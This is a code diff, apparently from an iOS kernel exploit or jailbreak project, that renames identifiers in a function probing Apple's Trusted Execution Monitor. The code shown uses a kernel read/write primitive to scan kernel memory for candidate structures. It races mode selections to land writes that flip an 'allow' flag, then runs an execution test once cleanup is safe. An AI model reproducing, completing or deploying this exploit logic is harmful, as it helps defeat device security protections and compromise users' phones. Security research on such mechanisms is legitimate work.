@@ -580,13 +571,13 @@ void DemoRunTxmProbe1(void (^completion)(BOOL passed)) {
               TXMP1_LOG(@"SCAN m=%d snaps=%d ops/s=%.0f okFrac=%.3f strict/s=%.0f catA/s=%.0f catB/s=%.0f n0tot=%llu lastErr=%u hist={%@} n0hist={%@}",
                         m, snaps, opsRate, opsRate > 0 ? (double)okOps / (opsRate * secs) : 0.0,
                         (double)strict / secs, (double)catA / secs, (double)catB / secs, (unsigned long long)n0tot,
-                        gP1lErr[m], hs, nh);
+                        gP1mErr[m], hs, nh);
           }
 
           // Phase 2: race on best modes (interleave top 2 if close, else best)
           int bestM = 0;
-          for (int m = 1; m < P1L_NMODES; m++) if (modeTargetRate[m] > modeTargetRate[bestM]) bestM = m;
-          int bestSum = 0; for (int m = 0; m < P1L_NMODES; m++) bestSum += (int)modeTargetRate[m];
+          for (int m = 1; m < P1M_NMODES; m++) if (modeTargetRate[m] > modeTargetRate[bestM]) bestM = m;
+          int bestSum = 0; for (int m = 0; m < P1M_NMODES; m++) bestSum += (int)modeTargetRate[m];
           TXMP1_LOG(@"RACE START bestMode=%d bestRate=%.0f sumRates=%d", bestM, modeTargetRate[bestM], bestSum);
 
           uint64_t wOK = 0, landed = 0, strictSeen = 0, catAseen = 0, catBseen = 0;
@@ -595,28 +586,28 @@ void DemoRunTxmProbe1(void (^completion)(BOOL passed)) {
           clock_gettime(CLOCK_MONOTONIC, &tsStart);
           tsLog = tsStart;
           int snapCount = 0;
-          gP1lMode = bestM; __sync_synchronize();
+          gP1mMode = bestM; __sync_synchronize();
 
           while (!hit) {
               snapCount++;
               if (krw_kreadbuf(ksBase, buf, 0x4000) == KRWStatusOK) {
-                  P1lCand cands[16];
+                  P1mCand cands[16];
                   int nc = 0;
                   for (uint32_t o = 0x40; o <= 0x3e00 && nc < 16; o += 8) {
-                      uint64_t csPtr = P1lRd64(buf + o + 8);
+                      uint64_t csPtr = P1mRd64(buf + o + 8);
                       if (csPtr != ksBase + o + 0xd8) continue;
-                      uint64_t pPtr = P1lRd64(buf + o);
+                      uint64_t pPtr = P1mRd64(buf + o);
                       if ((pPtr & 7) || pPtr < csPtr || (pPtr - csPtr) > 0x50 || ((pPtr - csPtr) & 0xf)) continue;
                       uint32_t pOff = (uint32_t)(pPtr - ksBase);
                       uint32_t csOff = (uint32_t)(csPtr - ksBase);
                       if (pOff + 0x20 > 0x4000 || csOff + 8 > 0x4000 || pOff < 0x100) continue;
-                      uint32_t sel = P1lRd32(buf + pOff);
-                      uint32_t na = P1lRd32(buf + pOff + 0xc);
-                      uint32_t nout = P1lRd32(buf + pOff + 0x10);
+                      uint32_t sel = P1mRd32(buf + pOff);
+                      uint32_t na = P1mRd32(buf + pOff + 0xc);
+                      uint32_t nout = P1mRd32(buf + pOff + 0x10);
                       if (sel < 1 || sel > 56 || sel == 41 || sel == 2 || nout != 0 || na < 1 || na > 5) continue;
-                      uint64_t regs0 = P1lRd64(buf + o + 0x18);
+                      uint64_t regs0 = P1mRd64(buf + o + 0x18);
                       if (regs0 < 0x1000000ULL || regs0 >= 0xffffff0000000000ULL) continue;
-                      uint64_t c0 = P1lRd64(buf + csOff);
+                      uint64_t c0 = P1mRd64(buf + csOff);
                       BOOL isA = (c0 == txmAS);
                       BOOL isB = (!isA && (sel == 21 || sel == 24));
                       strictSeen++;
@@ -664,7 +655,7 @@ void DemoRunTxmProbe1(void (^completion)(BOOL passed)) {
                   tsLog = tsNow;
                   uint8_t abNow = 0; TXMP1Read(txmAS + 0x30, &abNow, 1); allowAfter = abNow;
                   TXMP1_LOG(@"RACE t=%.1fs mode=%d snaps=%d strictSeen=%llu catA=%llu catB=%llu wOK=%llu landed=%llu allow=%u ops=%llu",
-                            elapsed, (int)gP1lMode, snapCount, (unsigned long long)strictSeen,
+                            elapsed, (int)gP1mMode, snapCount, (unsigned long long)strictSeen,
                             (unsigned long long)catAseen, (unsigned long long)catBseen,
                             (unsigned long long)wOK, (unsigned long long)landed, allowAfter, (unsigned long long)gECycles);
               }
@@ -700,7 +691,7 @@ void DemoRunTxmProbe1(void (^completion)(BOOL passed)) {
       TXMP1_LOG(@"TXMP1 DONE krw_deinit=%d PASS", ds);
       if ((allowAfter & 1) && ds == KRWStatusOK) {
           // Safe now: socket queues restored, SIGKILL cannot panic phone. Runner keeps stream open 4s after DONE.
-          P1lPostDeinitExecTest();
+          P1mPostDeinitExecTest();
       }
       finish(ds == KRWStatusOK);
     });
